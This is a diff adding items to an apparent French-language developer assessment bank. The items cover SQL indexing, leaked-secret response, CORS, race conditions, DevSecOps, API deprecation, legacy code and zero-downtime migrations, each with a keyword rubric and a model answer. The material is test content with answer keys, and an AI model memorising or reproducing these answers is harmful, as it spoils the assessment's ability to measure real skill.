+        {"label": "Problème N+1 (une requête par ligne) côté ORM", "weight": 2, "any": ["n\\+1", "une requete par", "select_related", "prefetch", "joinedload", "selectinload"]},
+        {"label": "Pagination et sélection des colonnes nécessaires", "weight": 1, "any": ["pagination", "limit", "colonnes", "select \\*"]}
+      ],
+      "min_words": 30,
+      "expected": "Mesurer quelles requêtes s'exécutent (journal des requêtes lentes, debug toolbar, APM) ; souvent un problème N+1 de l'ORM (une requête par commande pour charger le client) → jointure/prefetch ; EXPLAIN (ANALYZE) sur la requête principale pour repérer un scan complet → index sur les colonnes de filtre/tri ; pagination (LIMIT/curseur) et sélection des seules colonnes utiles ; re-mesurer après correction.",
+      "explanation": "200 000 lignes est un petit volume pour une base de données : la lenteur vient presque toujours d'un mauvais plan d'exécution (absence d'index) ou d'un nombre excessif de requêtes (N+1). On mesure avant de corriger, puis on vérifie le gain.",
+      "example": "La page exécutait 201 requêtes (1 + 200 pour les clients). Avec selectinload : 2 requêtes, 80 ms.",
+      "command": "EXPLAIN ANALYZE SELECT * FROM orders WHERE customer_id = 42 ORDER BY created_at DESC LIMIT 50;\nCREATE INDEX idx_orders_customer_created ON orders (customer_id, created_at DESC);",
+      "pitfall": "Ajouter des index sur toutes les colonnes : les écritures ralentissent et la plupart des index ne servent jamais.",
+      "followup": "Pourquoi l'ordre des colonnes dans un index composite est-il important ?",
+      "time": 300,
+      "skills": ["SQL", "Performance", "ORM"], "sources": ["https://use-the-index-luke.com/fr"]
+    },
+    {
+      "id": "dev-4-03", "subdomain": "Git", "level": 4, "type": "diagnostic", "format": "rubric",
+      "prompt": "Un collègue a poussé sur la branche principale un commit contenant un fichier .env avec la clé d'API de production. Que fais-tu, dans l'ordre ?",
+      "rubric": [
+        {"label": "Révoquer/faire tourner la clé immédiatement (priorité absolue)", "weight": 4, "any": ["revoq", "rotation", "regenerer la cle", "changer la cle", "invalider", "faire tourner"]},
+        {"label": "Vérifier l'utilisation frauduleuse de la clé (journaux du fournisseur)", "weight": 2, "any": ["journaux", "logs", "utilisation", "abus", "verifier"]},
+        {"label": "Nettoyer l'historique si nécessaire (git filter-repo/BFG) en sachant que c'est insuffisant", "weight": 1, "any": ["filter-repo", "bfg", "historique", "filter-branch"]},
+        {"label": "Prévention : .gitignore, détection de secrets (pre-commit, gitleaks, push protection)", "weight": 2, "any": ["gitignore", "gitleaks", "trufflehog", "pre-commit", "secret scanning", "push protection", "detect-secrets"]},
+        {"label": "Gestion des secrets hors du code (coffre, variables d'environnement CI)", "weight": 1, "any": ["coffre", "vault", "variable d'environnement", "secrets manager", "gestionnaire de secrets"]}
+      ],
+      "min_words": 30,
+      "expected": "1) Révoquer et remplacer la clé immédiatement : elle doit être considérée comme compromise (des robots scannent les dépôts en quelques minutes). 2) Vérifier dans les journaux du fournisseur toute utilisation anormale. 3) Supprimer le fichier et, si pertinent, réécrire l'historique (git filter-repo) — insuffisant seul (forks, clones, caches). 4) Prévenir la récidive : .env dans .gitignore, gitleaks en pre-commit et en CI, push protection, secrets stockés dans un coffre ou les variables protégées de la CI.",
+      "explanation": "Une fois poussé, un secret doit être considéré comme public. Réécrire l'historique ne le « dépublie » pas. Seule la révocation supprime le risque ; la prévention automatisée évite la répétition.",
+      "example": "Des clés AWS publiées sur GitHub sont exploitées pour du minage de cryptomonnaie en moins d'une heure.",
+      "command": "gitleaks detect --source . -v\ngit filter-repo --path .env --invert-paths\necho '.env' >> .gitignore",
+      "pitfall": "Faire un simple commit « suppression du .env » et considérer le problème réglé.",
+      "followup": "Comment configurer un hook pre-commit qui bloque les secrets ?",
+      "time": 240,
+      "skills": ["Git", "Gestion des secrets", "Réponse à incident"], "sources": ["https://github.com/gitleaks/gitleaks", "https://github.com/newren/git-filter-repo"]
+    },
+    {
+      "id": "dev-4-04", "subdomain": "HTTP", "level": 4, "type": "diagnostic", "format": "single",
+      "prompt": "Ton application front-end (https://app.exemple.fr) appelle https://api.exemple.fr et la console affiche : « blocked by CORS policy: No 'Access-Control-Allow-Origin' header ». Quelle est la bonne correction ?",
+      "choices": [
+        {"text": "Configurer l'API pour renvoyer Access-Control-Allow-Origin: https://app.exemple.fr (et gérer la requête preflight OPTIONS si nécessaire)", "correct": true, "why": "C'est le serveur de l'API qui autorise explicitement l'origine."},
+        {"text": "Mettre Access-Control-Allow-Origin: * avec Access-Control-Allow-Credentials: true", "why": "Combinaison refusée par les navigateurs et dangereuse."},
+        {"text": "Désactiver CORS dans le navigateur", "why": "Ne fonctionne que sur ton poste et affaiblit ta sécurité."},
+        {"text": "Passer l'API en HTTP", "why": "Aggrave la sécurité et ne règle pas CORS."}
+      ],
+      "expected": "Autoriser explicitement l'origine de l'application côté API (liste blanche), avec gestion du preflight.",
+      "explanation": "CORS est une protection du navigateur : par défaut, un script d'une origine ne peut pas lire les réponses d'une autre origine. Le serveur cible décide qui il autorise. Refléter aveuglément l'en-tête Origin de la requête équivaut à « * » et peut exposer des données avec credentials.",
+      "example": "Access-Control-Allow-Origin: https://app.exemple.fr\nVary: Origin\nAccess-Control-Allow-Credentials: true",
+      "command": "curl -si -X OPTIONS https://api.exemple.fr/items -H 'Origin: https://app.exemple.fr' -H 'Access-Control-Request-Method: POST' | grep -i access-control",
+      "pitfall": "Refléter n'importe quelle origine avec Allow-Credentials: true.",
+      "followup": "Pourquoi CORS ne protège-t-il pas l'API contre des requêtes envoyées par curl ?",
+      "skills": ["HTTP", "CORS", "Sécurité web"], "sources": ["https://developer.mozilla.org/fr/docs/Web/HTTP/CORS"]
+    },
+    {
+      "id": "dev-4-05", "subdomain": "Débogage", "level": 4, "type": "reasoning", "format": "rubric",
+      "prompt": "Deux requêtes simultanées achètent le dernier article en stock : les deux réussissent et le stock passe à -1. Explique le problème et les solutions.",
+      "rubric": [
+        {"label": "Condition de course (lecture puis écriture non atomique)", "weight": 3, "any": ["condition de course", "race condition", "concurren", "non atomique", "simultan"]},
+        {"label": "Mise à jour atomique conditionnelle en SQL (UPDATE … WHERE stock > 0)", "weight": 3, "any": ["update .*where .*stock\\s*>", "atomique", "where stock"]},
+        {"label": "Verrouillage (SELECT … FOR UPDATE) ou verrou optimiste (version)", "weight": 2, "any": ["for update", "verrou", "lock", "optimiste", "version"]},
+        {"label": "Contrainte en base (CHECK stock >= 0) et transaction", "weight": 1, "any": ["check", "contrainte", "transaction"]},
+        {"label": "Test de concurrence pour vérifier", "weight": 1, "any": ["test", "charge", "concurrent"]}
+      ],
+      "min_words": 30,
+      "expected": "Condition de course : les deux requêtes lisent stock = 1, puis écrivent stock - 1. Solutions : UPDATE articles SET stock = stock - 1 WHERE id = :id AND stock > 0 et vérifier le nombre de lignes modifiées ; ou SELECT … FOR UPDATE dans une transaction ; ou verrou optimiste avec colonne version ; ajouter une contrainte CHECK (stock >= 0) comme filet de sécurité ; écrire un test concurrent.",
+      "explanation": "Le motif « lire, décider dans le code, écrire » n'est pas sûr dès qu'il y a de la concurrence. La base de données sait garantir l'atomicité : il faut déplacer la condition dans l'instruction d'écriture ou verrouiller la ligne.",
+      "example": "rows = db.execute(\"UPDATE articles SET stock = stock - 1 WHERE id = ? AND stock > 0\", (aid,)).rowcount\nif rows == 0: raise RuptureDeStock()",
+      "command": "ALTER TABLE articles ADD CONSTRAINT stock_positif CHECK (stock >= 0);",
+      "pitfall": "Ajouter un « if stock > 0 » dans le code applicatif en pensant que cela suffit.",
+      "followup": "Pourquoi le même raisonnement s'applique-t-il au quota quotidien de CyberMind ?",
+      "time": 300,
+      "skills": ["Concurrence", "SQL", "Débogage"], "sources": ["https://www.postgresql.org/docs/current/explicit-locking.html"]
+    },
+    {
+      "id": "dev-5-01", "subdomain": "Architecture client-serveur", "level": 5, "type": "case_study", "format": "rubric",
+      "prompt": "Une application monolithique PHP/MySQL doit supporter une charge multipliée par 10 lors d'un événement commercial. Propose une stratégie d'évolution réaliste.",
+      "rubric": [
+        {"label": "Mesurer : tests de charge et profil des goulots", "weight": 3, "any": ["test de charge", "mesur", "profil", "goulot", "k6", "locust", "jmeter"]},
+        {"label": "Cache (HTTP/CDN, applicatif Redis, OPcache)", "weight": 2, "any": ["cache", "cdn", "redis", "memcached", "opcache"]},
+        {"label": "Mise à l'échelle horizontale du web (stateless, sessions partagées, répartiteur)", "weight": 2, "any": ["horizontal", "stateless", "repartiteur", "load balancer", "plusieurs serveurs", "sessions partagees"]},
+        {"label": "Base de données : index, réplicas en lecture, pool de connexions", "weight": 2, "any": ["replica", "replique", "lecture", "index", "pool"]},
+        {"label": "Traitements asynchrones (files de messages)", "weight": 1, "any": ["asynchrone", "file", "queue", "worker", "rabbitmq"]},
+        {"label": "Éviter la réécriture totale / microservices prématurés", "weight": 1, "any": ["pas de reecriture", "eviter de tout reecrire", "microservices premature", "progressi", "incrementa"]}
+      ],
+      "min_words": 50,
+      "expected": "Mesurer d'abord (tests de charge reproduisant le scénario, profilage) ; mettre en cache ce qui peut l'être (CDN pour le statique, cache HTTP, Redis pour les données chaudes, OPcache) ; rendre le web sans état (sessions dans Redis) et le dupliquer derrière un répartiteur ; base de données : index, requêtes optimisées, réplicas en lecture, pool de connexions ; déporter les tâches lentes (e-mails, PDF) dans des files asynchrones ; plan de dégradation gracieuse ; éviter une réécriture complète en microservices juste avant l'événement.",
+      "explanation": "La montée en charge suit le goulot le plus serré : on mesure, on lève ce goulot, on mesure à nouveau. Les solutions incrémentales et éprouvées (cache, duplication, réplicas) sont plus sûres qu'un changement d'architecture radical sous contrainte de délai.",
+      "example": "90 % des requêtes portaient sur le catalogue, quasi statique : un cache de 60 s a divisé la charge de la base par 20.",
+      "command": "k6 run --vus 500 --duration 10m scenario.js",
+      "pitfall": "Passer en microservices sur Kubernetes à trois semaines de l'événement.",
+      "followup": "Qu'est-ce que la dégradation gracieuse et comment l'appliquer ici ?",
+      "time": 420,
+      "skills": ["Architecture", "Performance", "Scalabilité"], "sources": ["https://12factor.net/fr/"]
+    },
+    {
+      "id": "dev-5-02", "subdomain": "Sécurité Web", "level": 5, "type": "reasoning", "format": "rubric",
+      "prompt": "Ton équipe veut intégrer la sécurité dans tout le cycle de développement (DevSecOps). Quelles pratiques mets-tu en place, et à quelle étape ?",
+      "rubric": [
+        {"label": "Conception : exigences et threat modeling", "weight": 2, "any": ["threat model", "modelisation des menaces", "exigences", "conception"]},
+        {"label": "Code : revue de code, linters sécurité, détection de secrets", "weight": 2, "any": ["revue de code", "code review", "linter", "semgrep", "bandit", "secret"]},
+        {"label": "CI : SAST, SCA (dépendances), scan d'images", "weight": 3, "any": ["sast", "sca", "dependances", "dependabot", "trivy", "pip-audit", "npm audit", "scan"]},
+        {"label": "Pré-production : DAST, tests de sécurité automatisés", "weight": 1, "any": ["dast", "zap", "test de securite"]},
+        {"label": "Production : supervision, journalisation, gestion des vulnérabilités", "weight": 1, "any": ["supervision", "journalis", "monitoring", "vulnerabilit"]},
+        {"label": "Culture : formation, champions sécurité, seuils bloquants raisonnables", "weight": 1, "any": ["formation", "champion", "culture", "seuil", "bloquant"]}
+      ],
+      "min_words": 50,
+      "expected": "Conception : exigences de sécurité (ASVS) et threat modeling des nouvelles fonctionnalités. Développement : revues de code avec liste de contrôle, linters de sécurité (Semgrep, Bandit), détection de secrets en pre-commit. CI : SAST, analyse des dépendances (SCA, pip-audit, Dependabot), scan des images (Trivy), seuils bloquants sur les vulnérabilités critiques. Pré-production : DAST (ZAP), tests d'autorisation automatisés. Production : journalisation, supervision, gestion des vulnérabilités et des correctifs. Culture : formation, champions sécurité, éviter les alertes ignorées.",
+      "explanation": "Corriger une faille coûte d'autant moins cher qu'elle est détectée tôt (shift left). Mais des outils trop bruyants ou bloquants à tort sont contournés : il faut des seuils réalistes et une culture partagée.",
+      "example": "Pipeline : lint → tests → semgrep → pip-audit → build → trivy image → déploiement préprod → ZAP baseline.",
+      "command": "semgrep --config auto .\npip-audit\ntrivy image monapp:latest",
+      "pitfall": "Activer dix scanners qui produisent des centaines d'alertes jamais traitées.",
+      "followup": "Comment gérer une vulnérabilité critique dans une dépendance sans correctif disponible ?",
+      "time": 420,
+      "skills": ["DevSecOps", "SDLC sécurisé"], "sources": ["OWASP SAMM", "OWASP ASVS"]
+    },
+    {
+      "id": "dev-5-03", "subdomain": "API REST", "level": 5, "type": "reasoning", "format": "rubric",
+      "prompt": "Tu dois faire évoluer une API utilisée par 40 clients externes en modifiant le format d'une réponse (renommage et suppression de champs). Comment procèdes-tu sans casser les intégrations ?",
+      "rubric": [
+        {"label": "Versionnement de l'API (v2) ou changements rétrocompatibles", "weight": 3, "any": ["version", "v2", "retrocompat", "compatib"]},
+        {"label": "Période de dépréciation annoncée (en-têtes Deprecation/Sunset, documentation)", "weight": 2, "any": ["deprecat", "sunset", "depreci", "periode de transition", "calendrier"]},
+        {"label": "Communication aux clients et changelog", "weight": 2, "any": ["communi", "changelog", "annonce", "informer"]},
+        {"label": "Mesurer l'usage des anciens champs/versions avant suppression", "weight": 2, "any": ["mesur", "usage", "telemetr", "journaux", "qui utilise"]},
+        {"label": "Tests de contrat (OpenAPI, consumer-driven contracts)", "weight": 1, "any": ["contrat", "openapi", "pact", "schema"]}
+      ],
+      "min_words": 40,
+      "expected": "Les ajouts de champs sont rétrocompatibles ; renommer ou supprimer ne l'est pas. Publier une v2 (ou ajouter les nouveaux champs en conservant les anciens), annoncer une période de dépréciation avec date de fin (en-têtes Deprecation/Sunset, changelog, courriel), mesurer qui appelle encore l'ancien format, accompagner les retardataires, puis retirer. Garantir le contrat par des tests (schéma OpenAPI, tests de contrat consommateurs).",
+      "explanation": "Une API publique est un contrat. Les changements cassants exigent versionnement, communication et une transition mesurée, sinon ce sont les clients qui découvrent la panne en production.",
+      "example": "Deprecation: true\nSunset: Wed, 30 Sep 2026 23:59:59 GMT\nLink: <https://api.exemple.fr/docs/migration-v2>; rel=\"deprecation\"",
+      "command": "# Comparer deux contrats : oasdiff breaking openapi-v1.yaml openapi-v2.yaml",
+      "pitfall": "Modifier le format en place en considérant que « les clients s'adapteront ».",
+      "followup": "Quelles sont les stratégies de versionnement (URL, en-tête, paramètre) et leurs compromis ?",
+      "time": 360,
+      "skills": ["API REST", "Gestion du changement"], "sources": ["RFC 8594 (Sunset)"]
+    },
+    {
+      "id": "dev-5-04", "subdomain": "Programmation orientée objet", "level": 5, "type": "script_analysis", "format": "rubric",
+      "prompt": "Ce code calcule des frais de livraison. Explique pourquoi il est difficile à maintenir et propose une meilleure conception.",
+      "context": "def frais(commande):\n    if commande.transporteur == 'colissimo':\n        if commande.poids < 1: return 5\n        elif commande.poids < 5: return 8\n        else: return 12\n    elif commande.transporteur == 'chronopost':\n        if commande.express: return 25\n        return 15 + commande.poids * 0.5\n    elif commande.transporteur == 'relais':\n        return 4 if commande.pays == 'FR' else 9\n    # 14 autres transporteurs…",
+      "rubric": [
+        {"label": "Violation open/closed : chaque transporteur oblige à modifier la fonction", "weight": 2, "any": ["ouvert.*ferme", "open.?closed", "modifier la fonction", "chaque nouveau", "ocp"]},
+        {"label": "Polymorphisme / pattern Stratégie (une classe ou fonction par transporteur)", "weight": 3, "any": ["strategie", "strategy", "polymorph", "classe par transporteur", "interface", "protocole"]},
+        {"label": "Registre/dictionnaire de transporteurs", "weight": 1, "any": ["registre", "dictionnaire", "dict", "mapping"]},
+        {"label": "Barèmes en données/configuration plutôt qu'en code", "weight": 2, "any": ["configuration", "donnees", "bareme", "table", "fichier"]},
+        {"label": "Testabilité (tests unitaires par transporteur)", "weight": 1, "any": ["test"]}
+      ],
+      "min_words": 35,
+      "expected": "La fonction grossit à chaque transporteur, mélange règles et structure, et tout changement risque de casser les autres cas (violation du principe ouvert/fermé). Conception : une interface CalculFrais (ou Protocol) avec une implémentation par transporteur (pattern Stratégie), un registre {nom: stratégie}, et des barèmes externalisés en données (JSON/base) quand ils changent souvent. Chaque stratégie a ses tests unitaires.",
+      "explanation": "Le polymorphisme remplace les longues chaînes de conditions sur un « type » : ajouter un transporteur devient un ajout, pas une modification. Externaliser les barèmes permet aux équipes métier de les ajuster sans redéploiement.",
+      "example": "class Colissimo:\n    def frais(self, c): return 5 if c.poids < 1 else 8 if c.poids < 5 else 12\nTRANSPORTEURS = {'colissimo': Colissimo(), 'chronopost': Chronopost()}\ndef frais(c): return TRANSPORTEURS[c.transporteur].frais(c)",
+      "command": "python3 -m pytest tests/test_frais.py -v",
+      "pitfall": "Créer une hiérarchie de classes complexe là où un simple dictionnaire de fonctions suffirait.",
+      "followup": "Quand un dictionnaire de fonctions est-il préférable à des classes ?",
+      "time": 360,
+      "skills": ["Conception", "POO", "Refactoring"], "sources": ["Refactoring (Martin Fowler) — Replace Conditional with Polymorphism"]
+    },
+    {
+      "id": "dev-6-01", "subdomain": "Sécurité Web", "level": 6, "type": "simulation", "format": "rubric",
+      "prompt": "MISSION — Tu es développeur senior. Un chercheur signale par e-mail qu'il peut accéder aux documents d'autres clients sur votre application en modifiant un identifiant dans l'URL. Gère la situation de bout en bout.",
+      "rubric": [
+        {"label": "Accuser réception, remercier, cadre de divulgation responsable", "weight": 1, "any": ["accuser reception", "remercier", "divulgation", "chercheur", "repondre"]},
+        {"label": "Reproduire et qualifier (IDOR/BOLA, étendue des données)", "weight": 2, "any": ["reproduire", "idor", "bola", "qualifier", "etendue"]},
+        {"label": "Correctif rapide côté serveur (contrôle d'autorisation par objet) + test", "weight": 3, "any": ["controle d'autorisation", "autorisation", "proprietaire", "verifier que", "correctif", "test"]},
+        {"label": "Rechercher une exploitation passée dans les journaux", "weight": 2, "any": ["journaux", "logs", "exploitation", "acces anormaux", "passe"]},
+        {"label": "Obligations : DPO, CNIL sous 72 h si violation de données, information des clients", "weight": 2, "any": ["cnil", "72", "dpo", "rgpd", "notification", "informer les clients"]},
+        {"label": "Généraliser : audit des autres routes, tests automatisés d'autorisation", "weight": 2, "any": ["autres routes", "autres endpoints", "audit", "generalis", "tests automatis", "regression"]}
+      ],
+      "min_words": 80,
+      "expected": "Accuser réception et remercier le chercheur, convenir d'un délai de divulgation. Reproduire en environnement de test et qualifier (BOLA/IDOR, types de documents, nombre de clients). Corriger en priorité : vérification côté serveur que le document appartient à l'utilisateur authentifié (filtre en requête), test de non-régression, déploiement accéléré. Analyser les journaux pour savoir si d'autres ont exploité la faille. Impliquer le DPO : si des données personnelles ont été consultées par des tiers, notification à la CNIL sous 72 h et information des personnes si risque élevé. Généraliser : auditer toutes les routes qui reçoivent un identifiant, ajouter des tests d'autorisation automatisés, mettre en place une politique de divulgation (security.txt). Rapport et retour d'expérience.",
+      "explanation": "Un professionnel traite la vulnérabilité comme un incident : correction rapide, évaluation de l'exploitation, respect des obligations légales, et correction de la cause racine (absence de contrôles d'autorisation systématiques).",
+      "example": "GET /documents/8812 → le serveur cherchait le document par id sans filtrer par client_id.",
+      "command": "# Correctif : Document.query.filter_by(id=doc_id, client_id=current_user.client_id).first_or_404()\n# Journaux : accès à des documents dont client_id ≠ client de la session",
+      "pitfall": "Corriger discrètement sans vérifier si des données ont déjà fuité ni informer le DPO.",
+      "followup": "Que contient un fichier security.txt et pourquoi le publier ?",
+      "time": 900,
+      "skills": ["Gestion de vulnérabilité", "Sécurité web", "RGPD"], "sources": ["RFC 9116 (security.txt)", "RGPD art. 33-34"]
+    },
+    {
+      "id": "dev-6-02", "subdomain": "Architecture client-serveur", "level": 6, "type": "simulation", "format": "rubric",
+      "prompt": "MISSION — On te confie une application Python critique, sans tests, écrite il y a 8 ans par une personne partie depuis. Elle doit évoluer chaque mois. Présente ton plan pour la reprendre en main sans casser la production.",
+      "rubric": [
+        {"label": "Comprendre : lire, cartographier, faire tourner localement, documenter", "weight": 2, "any": ["cartograph", "comprendre", "documenter", "lire le code", "faire tourner", "inventaire"]},
+        {"label": "Tests de caractérisation avant de modifier", "weight": 3, "any": ["caracterisation", "golden", "snapshot", "tests? avant", "filet de securite", "tests de non-regression"]},
+        {"label": "CI, versions des dépendances figées, environnement reproductible", "weight": 2, "any": ["ci", "integration continue", "requirements", "lock", "reproductible", "docker", "venv"]},
+        {"label": "Refactoring par petites étapes (pas de réécriture totale)", "weight": 2, "any": ["petites etapes", "incrementa", "progressi", "pas de reecriture", "strangler", "etrangleur"]},
+        {"label": "Supervision, journalisation et déploiement avec retour arrière", "weight": 1, "any": ["supervision", "journalis", "monitoring", "retour arriere", "rollback"]},
+        {"label": "Mise à jour des dépendances / sécurité (Python obsolète)", "weight": 1, "any": ["mise a jour", "dependances", "python 2", "obsolete", "securite"]}
+      ],
+      "min_words": 70,
+      "expected": "1) Comprendre : faire tourner l'application localement, cartographier modules, données, intégrations, documenter au fil de l'eau. 2) Sécuriser le changement : figer les dépendances, environnement reproductible, intégration continue. 3) Écrire des tests de caractérisation sur les comportements actuels (même s'ils semblent faux) aux points critiques. 4) Améliorer par petites étapes avec revue de code ; pas de réécriture complète ; éventuellement pattern « étrangleur » pour remplacer des parties. 5) Ajouter journalisation et supervision ; déploiements avec retour arrière. 6) Traiter la dette de sécurité (version de Python, dépendances vulnérables) de façon planifiée.",
+      "explanation": "Le code hérité est du code sans tests : la priorité est de créer un filet de sécurité avant toute modification. Les réécritures complètes échouent souvent car elles perdent des règles métier implicites.",
+      "example": "Un test de caractérisation enregistre la sortie actuelle de 200 factures réelles anonymisées et la compare après chaque modification.",
+      "command": "pip freeze > requirements.lock\npython3 -m pytest --cov=app\npip-audit",
+      "pitfall": "Annoncer une réécriture complète « en six mois » et bloquer les évolutions pendant ce temps.",
+      "followup": "Comment fonctionne le pattern « Strangler Fig » ?",
+      "time": 900,
+      "skills": ["Code hérité", "Refactoring", "Tests"], "sources": ["Michael Feathers, Working Effectively with Legacy Code", "https://martinfowler.com/bliki/StranglerFigApplication.html"]
+    },
+    {
+      "id": "dev-6-03", "subdomain": "Bases de données", "level": 6, "type": "simulation", "format": "rubric",
+      "prompt": "MISSION — Tu dois ajouter une colonne NOT NULL et renommer une colonne dans une table PostgreSQL de 80 millions de lignes utilisée 24 h/24, sans interruption de service. Décris ta stratégie.",
+      "rubric": [
+        {"label": "Migration en plusieurs étapes (expand/contract)", "weight": 3, "any": ["expand", "contract", "plusieurs etapes", "en deux temps", "etapes"]},
+        {"label": "Ajouter la colonne nullable puis remplir par lots (backfill)", "weight": 2, "any": ["nullable", "par lots", "backfill", "batch"]},
+        {"label": "Contrainte NOT NULL ajoutée sans verrou long (NOT VALID puis VALIDATE)", "weight": 2, "any": ["not valid", "validate", "verrou", "lock"]},
+        {"label": "Renommage via nouvelle colonne + double écriture / compatibilité du code", "weight": 2, "any": ["double ecriture", "compatib", "nouvelle colonne", "vue", "les deux colonnes"]},
+        {"label": "Tests sur une copie de production, sauvegarde, plan de retour arrière", "weight": 1, "any": ["copie", "sauvegarde", "retour arriere", "rollback", "preprod"]}
+      ],
+      "min_words": 60,
+      "expected": "Approche expand/contract : 1) ajouter la nouvelle colonne nullable (opération rapide) ; 2) déployer un code qui écrit dans l'ancienne et la nouvelle colonne ; 3) remplir les lignes existantes par lots, avec pauses ; 4) ajouter une contrainte CHECK (col IS NOT NULL) NOT VALID puis VALIDATE CONSTRAINT (verrou faible), puis SET NOT NULL ; 5) basculer la lecture sur la nouvelle colonne ; 6) plus tard, retirer l'ancienne. Répéter sur une copie de production, sauvegarde, lock_timeout pour ne pas bloquer, plan de retour arrière à chaque étape.",
+      "explanation": "Certaines opérations DDL prennent un verrou exclusif ou réécrivent toute la table : sur 80 millions de lignes, cela bloque l'application. Découper la migration en étapes compatibles entre l'ancienne et la nouvelle version du code permet un déploiement sans interruption.",
+      "example": "SET lock_timeout = '3s';\nALTER TABLE orders ADD COLUMN currency text;\nALTER TABLE orders ADD CONSTRAINT currency_nn CHECK (currency IS NOT NULL) NOT VALID;\nALTER TABLE orders VALIDATE CONSTRAINT currency_nn;",
+      "command": "UPDATE orders SET currency = 'EUR' WHERE id BETWEEN :a AND :b AND currency IS NULL;",
+      "pitfall": "Lancer ALTER TABLE … RENAME + ALTER … SET NOT NULL en une fois pendant que l'ancien code tourne.",
+      "followup": "Pourquoi définir un lock_timeout court avant une migration en production ?",
+      "time": 900,
+      "skills": ["Migrations de base de données", "PostgreSQL", "Haute disponibilité"], "sources": ["https://www.postgresql.org/docs/current/sql-altertable.html"]
+    },
+    {
+      "id": "dev-6-04", "subdomain": "Débogage", "level": 6, "type": "simulation", "format": "rubric",
+      "prompt": "MISSION — Après le déploiement de vendredi, la consommation mémoire de l'API augmente lentement jusqu'au redémarrage des conteneurs toutes les 6 heures. Le déploiement contenait 40 commits. Conduis l'investigation.",
+      "rubric": [
+        {"label": "Mitiger d'abord (retour à la version précédente ou redémarrages planifiés)", "weight": 2, "any": ["rollback", "retour a la version", "version precedente", "mitig", "redemarrage planifie"]},
+        {"label": "Confirmer la fuite : courbe mémoire, corrélation avec le trafic/routes", "weight": 2, "any": ["courbe", "metrique", "correl", "graphique", "route", "trafic"]},
+        {"label": "Profilage mémoire (tracemalloc, memray, heap snapshot)", "weight": 3, "any": ["tracemalloc", "memray", "heap", "objgraph", "profil", "snapshot"]},
+        {"label": "Isoler le commit (bisect sur préproduction avec charge)", "weight": 2, "any": ["bisect", "dichotomie", "isoler le commit", "commit fautif"]},
+        {"label": "Causes typiques : cache non borné, accumulation de références, connexions non fermées", "weight": 1, "any": ["cache", "non borne", "reference", "connexion", "lru", "fermee"]},
+        {"label": "Test de non-régression et alerte mémoire", "weight": 1, "any": ["test", "alerte", "regression"]}
+      ],
+      "min_words": 70,
+      "expected": "Mitiger d'abord (retour arrière si possible). Confirmer et caractériser : croissance linéaire, liée à quelles routes ou à quel volume de trafic. Reproduire en préproduction avec une charge synthétique ; profiler (tracemalloc avec comparaisons d'instantanés, memray) pour identifier les allocations qui grossissent ; si la cause n'est pas évidente, dichotomie sur les 40 commits (git bisect avec test de charge). Causes fréquentes : cache dict non borné (remplacer par lru_cache(maxsize)), listes globales qui s'accumulent, sessions ou connexions non fermées. Corriger, ajouter un test d'endurance, une alerte sur la croissance mémoire et un rapport.",
+      "explanation": "Le professionnel sépare la restauration du service (mitigation) de la recherche de cause. Le profilage fournit des faits ; la bisection est une méthode systématique quand le changement est grand.",
+      "example": "Un dictionnaire module-level « cache_utilisateurs » ajouté pour accélérer une route, sans limite de taille ni expiration.",
+      "command": "python3 -X tracemalloc=25 app.py\n# snapshot1 = tracemalloc.take_snapshot(); … snapshot2.compare_to(snapshot1, 'lineno')[:10]\nmemray run -o out.bin app.py && memray flamegraph out.bin",
+      "pitfall": "Augmenter la limite mémoire des conteneurs : cela retarde le problème sans le résoudre.",
+      "followup": "Comment tracemalloc permet-il de comparer deux instantanés mémoire ?",
+      "time": 900,
+      "skills": ["Débogage", "Performance", "Production"], "sources": ["https://docs.python.org/fr/3/library/tracemalloc.html", "https://github.com/bloomberg/memray"]
+    }
+  ]
+}
